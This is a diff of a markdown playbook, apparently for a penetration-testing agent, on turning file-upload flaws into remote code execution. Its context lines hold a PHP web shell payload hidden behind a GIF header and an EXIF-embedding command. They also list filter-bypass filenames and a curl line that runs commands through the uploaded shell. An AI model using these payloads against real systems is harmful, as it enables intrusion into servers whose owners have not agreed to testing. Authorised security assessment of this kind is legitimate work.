@@ -7,13 +7,13 @@ tags: [vuln_assess, exploitation]
 # File Upload → RCE
 
 ## When this fires
-Any upload sink (avatar, doc, image, CSV/XML import, attachment) where you control filename, content-type, or bytes — and there's a chance the upload dir is web-served or interpreted.
+Any upload sink (avatar, doc, image, CSV/XML import, attachment) where you control filename, content-type, or bytes - and there's a chance the upload dir is web-served or interpreted.
 
 ## Detect
 1. Upload a benign file, find WHERE it lands (response URL, predictable `/uploads/<name>`, guess via ffuf).
-2. Probe the filter: try `.php`, `.phtml`, `.php5`, `.phar`, `.jsp`, `.aspx` — note what's rejected and HOW (extension vs MIME vs magic-byte vs content-scan).
+2. Probe the filter: try `.php`, `.phtml`, `.php5`, `.phar`, `.jsp`, `.aspx` - note what's rejected and HOW (extension vs MIME vs magic-byte vs content-scan).
 
-## Decide — which bypass
+## Decide - which bypass
 - **Extension blocklist** → `.phtml`/`.php5`/`.phar`/`.pht`; double `shell.php.jpg`; trailing `shell.php%00.jpg` (old); case `shell.PHP`; `.php.` (Apache).
 - **MIME check only** → keep `.php`, set `Content-Type: image/png`.
 - **Magic-byte/content check** → prepend `GIF89a;` or valid image header, then PHP: `GIF89a;<?php system($_GET['c']); ?>`. Or embed in EXIF (`exiftool -Comment='<?php ...?>' x.jpg`).
@@ -49,7 +49,7 @@ curl 'http://<t>/uploads/shell.phtml?c=id'             # execute → prove
 
 ### Cloud / Serverless upload sinks
 - **AWS S3 / Lambda / API Gateway**: Presigned URL upload → Lambda processes → RCE if Lambda runtime vulnerable (e.g., Log4Shell CVE-2021-44228 in Java Lambda).
-- **GCP Cloud Storage / Cloud Functions**: Same pattern — check Function runtime version.
+- **GCP Cloud Storage / Cloud Functions**: Same pattern - check Function runtime version.
 - **Azure Blob / Functions**: Check Function runtime / `WEBSITE_RUN_FROM_PACKAGE`.
 
 ### Tooling
